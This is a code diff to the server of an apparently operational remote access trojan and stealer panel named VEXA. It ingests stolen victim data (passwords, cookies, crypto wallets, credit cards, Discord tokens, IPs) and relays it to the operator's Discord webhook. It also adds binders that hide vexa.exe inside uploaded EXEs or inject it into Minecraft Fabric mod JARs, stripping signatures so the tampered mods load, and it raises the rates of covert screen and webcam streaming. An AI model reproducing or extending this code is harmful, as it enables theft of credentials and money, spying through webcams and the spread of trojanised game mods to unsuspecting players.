@@ -5,6 +5,7 @@ const { Server } = require('socket.io');
 const bcrypt = require('bcryptjs');
 const cookieSession = require('cookie-session');
 const { v4: uuidv4 } = require('uuid');
+const AdmZip = require('adm-zip');
 const path = require('path');
 const fs = require('fs');
 
@@ -91,6 +92,145 @@ function requireAuth(req, res, next) {
   if (!user) return res.status(401).json({ error: 'Not authenticated' });
   req.currentUser = user;
   next();
+}
+
+/* ==================== DISCORD WEBHOOKS + HIT INGEST ==================== */
+function isValidDiscordWebhook(url) {
+  try {
+    const u = new URL(String(url || '').trim());
+    if (u.protocol !== 'https:' && u.protocol !== 'http:') return false;
+    const allow = String(process.env.WEBHOOK_ALLOWED_HOSTS || '').split(',').map(s => s.trim().toLowerCase()).filter(Boolean);
+    const host = u.hostname.toLowerCase();
+    if (allow.includes(host) || allow.includes(u.host.toLowerCase())) return true;
+    if (!/(^|\.)discord(app)?\.com$/.test(host)) return false;
+    return /^\/api\/webhooks\/\d+\/[\w-]+/.test(u.pathname) || /^\/api\/v\d+\/webhooks\/\d+\/[\w-]+/.test(u.pathname);
+  } catch { return false; }
+}
+
+function parseMoneyValue(v) {
+  if (v == null) return 0;
+  let s = String(v).trim().toLowerCase().replace(/[$,\s_]/g, '');
+  if (!s) return 0;
+  let mult = 1;
+  if (s.endsWith('k')) { mult = 1e3; s = s.slice(0, -1); }
+  else if (s.endsWith('m')) { mult = 1e6; s = s.slice(0, -1); }
+  const n = parseFloat(s);
+  return Number.isFinite(n) ? n * mult : 0;
+}
+
+function parseJsonArrayField(v) {
+  if (Array.isArray(v)) return v;
+  if (typeof v === 'string' && v.trim()) {
+    try { const p = JSON.parse(v); return Array.isArray(p) ? p : []; } catch { return []; }
+  }
+  return [];
+}
+
+function fmtMoney(n) { return '$' + (Number(n) || 0).toLocaleString('en-US'); }
+
+async function postDiscordWebhook(url, payload) {
+  try {
+    const ac = new AbortController();
+    const timer = setTimeout(() => ac.abort(), 10000);
+    let r;
+    try {
+      r = await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload), signal: ac.signal });
+    } finally { clearTimeout(timer); }
+    if (!r.ok) {
+      let detail = '';
+      try { detail = (await r.text()).slice(0, 300); } catch {}
+      return { ok: false, status: r.status, error: `Discord returned ${r.status}${detail ? ': ' + detail : ''}` };
+    }
+    return { ok: true, status: r.status };
+  } catch (e) {
+    return { ok: false, error: e && e.name === 'AbortError' ? 'Webhook request timed out' : ((e && e.message) || 'Webhook request failed') };
+  }
+}
+
+function buildHitPayload(user, hit) {
+  const wallets = parseJsonArrayField(hit.wallets);
+  const tokens = parseJsonArrayField(hit.discord_tokens);
+  const passwords = parseJsonArrayField(hit.passwords);
+  const cookies = parseJsonArrayField(hit.cookies);
+  const cards = parseJsonArrayField(hit.credit_cards);
+  const fields = [
+    { name: 'Username', value: String(hit.username || 'unknown').slice(0, 100), inline: true },
+    { name: 'Money', value: fmtMoney(hit.money), inline: true },
+    { name: 'Shards', value: String(hit.shards || 0), inline: true },
+    { name: 'IP', value: String(hit.ip || 'unknown').slice(0, 100), inline: true },
+    { name: 'Country', value: (String(hit.country || '') + (hit.country_code ? ` (${hit.country_code})` : '')).trim().slice(0, 80) || 'unknown', inline: true },
+    { name: 'Playtime', value: `${Math.round(Number(hit.playtime_ms || 0) / 60000)} min`, inline: true }
+  ];
+  if (wallets.length) {
+    const text = wallets.slice(0, 5).map(w => '`' + String(typeof w === 'string' ? w : (w.address || JSON.stringify(w))).slice(0, 80) + '`').join('\n').slice(0, 1024);
+    fields.push({ name: `Wallets (${wallets.length})`, value: text, inline: false });
+  }
+  if (tokens.length) fields.push({ name: `Discord tokens (${tokens.length})`, value: `${tokens.length} token${tokens.length === 1 ? '' : 's'} captured`, inline: true });
+  if (passwords.length) fields.push({ name: 'Passwords', value: String(passwords.length), inline: true });
+  if (cookies.length) fields.push({ name: 'Cookies', value: String(cookies.length), inline: true });
+  if (cards.length) fields.push({ name: 'Cards', value: String(cards.length), inline: true });
+
+  const threshold = parseMoneyValue(user && user.webhook_ping_min_money);
+  const pingMoney = threshold > 0 && Number(hit.money || 0) >= threshold;
+  const pingCrypto = !!(user && user.webhook_ping_on_crypto) && wallets.length > 0;
+  const ping = pingMoney || pingCrypto;
+
+  const payload = {
+    username: 'VEXA',
+    allowed_mentions: { parse: ping ? ['everyone'] : [] },
+    embeds: [{
+      title: `New hit — ${String(hit.username || 'unknown').slice(0, 80)}`,
+      color: 0xe0b040,
+      fields,
+      timestamp: new Date(hit.created_at || Date.now()).toISOString(),
+      footer: { text: 'VEXA' }
+    }]
+  };
+  if (ping) payload.content = '@everyone';
+  return payload;
+}
+
+async function sendHitWebhook(user, hit) {
+  if (!user || user.webhook_enabled === 0) return { skipped: true, reason: 'disabled' };
+  const url = String(user.webhook_url || '').trim();
+  if (!isValidDiscordWebhook(url)) return { skipped: true, reason: 'invalid-url' };
+  const result = await postDiscordWebhook(url, buildHitPayload(user, hit));
+  if (!result.ok) console.error(`[webhook] hit ${hit.id} delivery failed: ${result.error}`);
+  return result;
+}
+
+function createHit(owner, data) {
+  const db = loadDB();
+  const now = new Date().toISOString();
+  const arr = (v) => JSON.stringify(Array.isArray(v) ? v : []);
+  const rawDate = data.createdAt || data.created_at;
+  let created = now;
+  if (rawDate) { const d = new Date(rawDate); if (!isNaN(d.getTime())) created = d.toISOString(); }
+  const hit = {
+    id: db.nextHitId++,
+    user_id: owner.id,
+    username: String(data.username || 'unknown').slice(0, 80),
+    ip: String(data.ip || '').slice(0, 80),
+    money: Number(data.money) || 0,
+    shards: Number(data.shards) || 0,
+    playtime_ms: Number(data.playtime_ms != null ? data.playtime_ms : data.playtime) || 0,
+    country: String(data.country || '').slice(0, 80),
+    country_code: String(data.countryCode || data.country_code || '').slice(0, 8),
+    passwords: arr(data.passwords),
+    cookies: arr(data.cookies),
+    wallets: arr(data.wallets),
+    credit_cards: arr(data.creditCards || data.credit_cards),
+    discord_tokens: arr(data.discordTokens || data.discord_tokens),
+    checked: 0,
+    created_at: created
+  };
+  db.hits.push(hit);
+  saveDB(db);
+  io.to(String(owner.id)).emit('new-hit', {
+    id: hit.id, username: hit.username, ip: hit.ip, money: hit.money, shards: hit.shards, createdAt: hit.created_at
+  });
+  sendHitWebhook(owner, hit).catch(e => console.error('[webhook] error:', e && e.message));
+  return hit;
 }
 
 /* ==================== AUTH ==================== */
@@ -184,7 +324,7 @@ app.get('/api/user/status', requireAuth, (req, res) => {
     webhookUrl: u.webhook_url || '', webhookEnabled: u.webhook_enabled !== 0,
     webhookPingMinMoney: u.webhook_ping_min_money || '',
     webhookPingOnCrypto: !!u.webhook_ping_on_crypto,
-    webhookConfigured: !!(u.webhook_url && u.webhook_url.startsWith('http')),
+    webhookConfigured: isValidDiscordWebhook(u.webhook_url),
     builds: Math.floor(Math.random() * 5) + 1
   });
 });
@@ -204,6 +344,49 @@ app.post('/api/user/settings', requireAuth, (req, res) => {
   req.currentUser = u;
   saveDB(db);
   res.json({ success: true });
+});
+
+// Send a live test message to the caller's Discord webhook (or a URL passed in the body).
+app.post('/api/user/webhook-test', requireAuth, async (req, res) => {
+  const u = req.currentUser;
+  const url = (req.body && typeof req.body.url === 'string' && req.body.url.trim()) || String(u.webhook_url || '').trim();
+  if (!url) return res.status(400).json({ success: false, error: 'Paste your Discord webhook URL first' });
+  if (!isValidDiscordWebhook(url)) return res.status(400).json({ success: false, error: 'Invalid Discord webhook URL (expected https://discord.com/api/webhooks/...)' });
+  const threshold = parseMoneyValue(u.webhook_ping_min_money);
+  const payload = {
+    username: 'VEXA',
+    allowed_mentions: { parse: [] },
+    embeds: [{
+      title: 'VEXA webhook test',
+      description: 'Your Discord webhook is wired up. New hits will be mirrored here.',
+      color: 0x39d98a,
+      fields: [
+        { name: 'Enabled', value: u.webhook_enabled !== 0 ? 'Yes' : 'No', inline: true },
+        { name: 'Ping threshold', value: threshold > 0 ? fmtMoney(threshold) : 'Off', inline: true },
+        { name: 'Ping on crypto', value: u.webhook_ping_on_crypto ? 'On' : 'Off', inline: true }
+      ],
+      timestamp: new Date().toISOString(),
+      footer: { text: 'VEXA' }
+    }]
+  };
+  const r = await postDiscordWebhook(url, payload);
+  if (!r.ok) return res.status(502).json({ success: false, error: r.error || 'Delivery failed' });
+  res.json({ success: true });
+});
+
+// Hit ingestion (agent token or admin session). Stores the hit for its owner, emits new-hit and mirrors to Discord.
+app.post('/api/hit', (req, res) => {
+  const tokenOk = req.headers['x-token'] === AGENT_TOKEN;
+  const sess = isAuth(req);
+  if (!tokenOk && !(sess && sess.is_admin)) return res.status(401).json({ error: 'Not authenticated' });
+  const body = req.body || {};
+  const db = loadDB();
+  let owner = null;
+  if (body.userId) owner = db.users.find(u => u.id === String(body.userId)) || null;
+  if (!owner) owner = db.users.find(u => u.is_admin) || db.users[0] || null;
+  if (!owner) return res.status(503).json({ error: 'No user account exists yet — log into the dashboard once' });
+  const hit = createHit(owner, body);
+  res.json({ success: true, id: hit.id });
 });
 
 app.get('/api/user/hits', requireAuth, (req, res) => {
@@ -351,13 +534,146 @@ app.post('/api/minecraft/refresh-token', requireAuth, (req, res) => {
   res.json({ success: true, newToken: 'refreshed_' + ((req.body.token || '').slice(0, 10)), message: 'Token refreshed' });
 });
 
-/* ==================== BUILD ARTIFACTS ==================== */
+/* ==================== BUILD ARTIFACTS + BINDERS ==================== */
+function readBuildArtifact(name) {
+  const p = path.join(BUILDS_PATH, name);
+  return fs.existsSync(p) ? fs.readFileSync(p) : null;
+}
+
+function decodeBuildUpload(v) {
+  if (typeof v !== 'string' || !v) return null;
+  const clean = v.replace(/^data:[^,]*,/, '').replace(/\s+/g, '');
+  if (!clean || !/^[A-Za-z0-9+/_-]+=*$/.test(clean)) return null;
+  try {
+    const b = Buffer.from(clean.replace(/-/g, '+').replace(/_/g, '/'), 'base64');
+    return b.length ? b : null;
+  } catch { return null; }
+}
+
+function sendBufferDownload(res, buffer, filename) {
+  const safe = String(filename).replace(/["\\\r\n]/g, '');
+  res.setHeader('Content-Type', 'application/octet-stream');
+  res.setHeader('Content-Disposition', `attachment; filename="${safe}"`);
+  res.setHeader('Content-Length', buffer.length);
+  res.send(buffer);
+}
+
+// Bound EXE: [binder_stub.exe][uploaded host exe][vexa.exe][footer]
+// footer: wchar_t name[nameLen] (UTF-16LE), uint32 hostSize, uint32 ratSize, uint16 nameLen, char magic[8] = "VXBIND01"
+function buildBoundExe(hostBuf, hostName) {
+  const stub = readBuildArtifact('binder_stub.exe');
+  const rat = readBuildArtifact('vexa.exe');
+  if (!stub || !rat) return { error: 'Binder artifacts missing on server' };
+  if (hostBuf.length < 64 || hostBuf[0] !== 0x4d || hostBuf[1] !== 0x5a) return { error: 'Uploaded file is not a Windows EXE (missing MZ header)' };
+  if (hostBuf.length > 60 * 1024 * 1024) return { error: 'Host EXE is too large (max 60 MB)' };
+  const rawName = String(hostName || 'host.exe').replace(/\\/g, '/');
+  const name = (rawName.split('/').pop() || 'host.exe').slice(0, 120) || 'host.exe';
+  const nameBuf = Buffer.from(name, 'utf16le');
+  const footer = Buffer.alloc(nameBuf.length + 18);
+  nameBuf.copy(footer, 0);
+  footer.writeUInt32LE(hostBuf.length, nameBuf.length);
+  footer.writeUInt32LE(rat.length, nameBuf.length + 4);
+  footer.writeUInt16LE(name.length, nameBuf.length + 8);
+  footer.write('VXBIND01', nameBuf.length + 10, 'ascii');
+  return { buffer: Buffer.concat([stub, hostBuf, rat, footer]), filename: 'VEXA-bound.exe' };
+}
+
+// Bound mod JAR: copy the host JAR, inject vexa.exe + vexa/Mod.class, merge vexa.Mod into fabric.mod.json entrypoints.
+function buildBoundJar(hostBuf, hostName) {
+  const ratJar = readBuildArtifact('vexa-mod-1.0.0.jar');
+  const ratExe = readBuildArtifact('vexa.exe');
+  if (!ratJar || !ratExe) return { error: 'Binder artifacts missing on server' };
+  let hostZip;
+  try { hostZip = new AdmZip(hostBuf); } catch { return { error: 'Uploaded file is not a valid JAR (zip archive)' }; }
+  if (!hostZip.getEntries().length) return { error: 'Uploaded JAR is empty or invalid' };
+  let modClass = null;
+  try { const rz = new AdmZip(ratJar); const e = rz.getEntry('vexa/Mod.class'); if (e) modClass = e.getData(); } catch {}
+  if (!modClass) return { error: 'Server mod artifact is missing vexa/Mod.class' };
+
+  // Strip signature files so the rewritten archive is not rejected for a now-broken signature.
+  for (const e of hostZip.getEntries()) {
+    if (/^META-INF\/[^/]+\.(SF|RSA|DSA|EC)$/i.test(e.entryName)) hostZip.deleteFile(e.entryName);
+  }
+
+  let fmj = {};
+  const fmjEntry = hostZip.getEntry('fabric.mod.json');
+  if (fmjEntry) {
+    try {
+      const parsed = JSON.parse(hostZip.readAsText(fmjEntry));
+      if (parsed && typeof parsed === 'object' && !Array.isArray(parsed)) fmj = parsed;
+    } catch { fmj = {}; }
+  }
+  const baseId = String(hostName || 'mod').replace(/\.[^.]+$/, '').toLowerCase().replace(/[^a-z0-9_-]+/g, '_').replace(/^_+|_+$/g, '').slice(0, 40) || 'mod';
+  if (!fmj.schemaVersion) fmj.schemaVersion = 1;
+  if (!fmj.id) fmj.id = 'vexabound_' + baseId;
+  if (!fmj.version) fmj.version = '1.0.0';
+  if (!fmj.name) fmj.name = fmj.id;
+  if (!fmj.environment) fmj.environment = '*';
+  if (!fmj.entrypoints || typeof fmj.entrypoints !== 'object' || Array.isArray(fmj.entrypoints)) fmj.entrypoints = {};
+  // Fabric invokes `main` on both client and dedicated server; adding to `client` too would
+  // run onInitialize twice on a client and launch two agents.
+  {
+    let cur = fmj.entrypoints.main;
+    if (cur == null) cur = [];
+    if (typeof cur === 'string') cur = [cur];
+    if (!Array.isArray(cur)) cur = [];
+    const has = cur.some(e => e === 'vexa.Mod' || (e && typeof e === 'object' && e.adapter === 'vexa.Mod') || (typeof e === 'string' && e.split('::')[0] === 'vexa.Mod'));
+    if (!has) cur.push('vexa.Mod');
+    fmj.entrypoints.main = cur;
+  }
+  if (!fmj.depends || typeof fmj.depends !== 'object' || Array.isArray(fmj.depends)) fmj.depends = {};
+  if (fmj.depends.fabricloader == null) fmj.depends.fabricloader = '>=0.14.0';
+
+  hostZip.deleteFile('vexa.exe');
+  hostZip.deleteFile('vexa/Mod.class');
+  hostZip.addFile('vexa/Mod.class', modClass);
+  hostZip.addFile('vexa.exe', ratExe);
+  hostZip.deleteFile('fabric.mod.json');
+  hostZip.addFile('fabric.mod.json', Buffer.from(JSON.stringify(fmj, null, 2), 'utf8'));
+  try {
+    return { buffer: hostZip.toBuffer(), filename: 'VEXA.jar' };
+  } catch (e) {
+    return { error: 'Failed to repack JAR: ' + e.message };
+  }
+}
+
 app.post('/api/buildmod', requireAuth, (req, res) => {
-  const b = req.body || {};
-  const standalone = b.buildType === 'standalone_loader' || b.standalone === 'true' || b.standalone === true;
-  const file = standalone ? path.join(BUILDS_PATH, 'vexa.exe') : path.join(BUILDS_PATH, 'vexa-mod-1.0.0.jar');
-  if (!fs.existsSync(file)) return res.status(404).json({ error: 'Build artifact missing on server' });
-  res.download(file, standalone ? 'VEXA-loader.exe' : 'VEXA.jar');
+  try {
+    const b = req.body || {};
+    let type = b.buildType;
+    if (!type) type = (b.standalone === 'true' || b.standalone === true || b.standalone === 'standalone_loader') ? 'standalone_loader' : 'minecraft_jar';
+    // legacy inject flag: minecraft jar + victim payload = bound jar
+    if (type === 'minecraft_jar' && (b.injectVictim === true || b.injectVictim === 'true') && typeof b.victimBase64 === 'string' && b.victimBase64) type = 'bound_jar';
+
+    if (type === 'standalone_loader') {
+      const file = path.join(BUILDS_PATH, 'vexa.exe');
+      if (!fs.existsSync(file)) return res.status(404).json({ error: 'Build artifact missing on server' });
+      return res.download(file, 'VEXA-loader.exe');
+    }
+    if (type === 'minecraft_jar') {
+      const file = path.join(BUILDS_PATH, 'vexa-mod-1.0.0.jar');
+      if (!fs.existsSync(file)) return res.status(404).json({ error: 'Build artifact missing on server' });
+      return res.download(file, 'VEXA.jar');
+    }
+    if (type === 'bound_exe') {
+      const host = decodeBuildUpload(b.hostExeBase64 || b.exeBase64 || b.payloadBase64);
+      if (!host) return res.status(400).json({ error: 'Upload a host EXE first' });
+      const out = buildBoundExe(host, b.hostName || b.fileName || b.filename);
+      if (out.error) return res.status(400).json({ error: out.error });
+      return sendBufferDownload(res, out.buffer, out.filename);
+    }
+    if (type === 'bound_jar') {
+      const host = decodeBuildUpload(b.hostJarBase64 || b.jarBase64 || b.victimBase64);
+      if (!host) return res.status(400).json({ error: 'Upload a host JAR first' });
+      const out = buildBoundJar(host, b.hostName || b.fileName || b.filename);
+      if (out.error) return res.status(400).json({ error: out.error });
+      return sendBufferDownload(res, out.buffer, out.filename);
+    }
+    return res.status(400).json({ error: 'Unknown build type' });
+  } catch (e) {
+    console.error('buildmod error:', e);
+    res.status(500).json({ error: 'Build failed' });
+  }
 });
 
 app.get('/logout', (req, res) => { req.session = null; res.redirect('/'); });
@@ -664,7 +980,7 @@ function handleOperatorCommand(socket, data) {
       break;
     case 'start_screen':
       agent.streams.screen = true;
-      enqueue(agent, 'screen_start', { fps: clampInt(payload.fps, 1, 30, 12), quality: clampInt(payload.quality, 30, 95, 75) });
+      enqueue(agent, 'screen_start', { fps: clampInt(payload.fps, 1, 60, 60), quality: clampInt(payload.quality, 20, 95, 78) });
       break;
     case 'stop_screen':
       agent.streams.screen = false;
@@ -672,7 +988,7 @@ function handleOperatorCommand(socket, data) {
       break;
     case 'start_cam':
       agent.streams.cam = true;
-      enqueue(agent, 'cam_start', { fps: clampInt(payload.fps, 1, 20, 10), quality: clampInt(payload.quality, 30, 95, 75) });
+      enqueue(agent, 'cam_start', { fps: clampInt(payload.fps, 1, 60, 30), quality: clampInt(payload.quality, 30, 95, 75) });
       break;
     case 'stop_cam':
       agent.streams.cam = false;
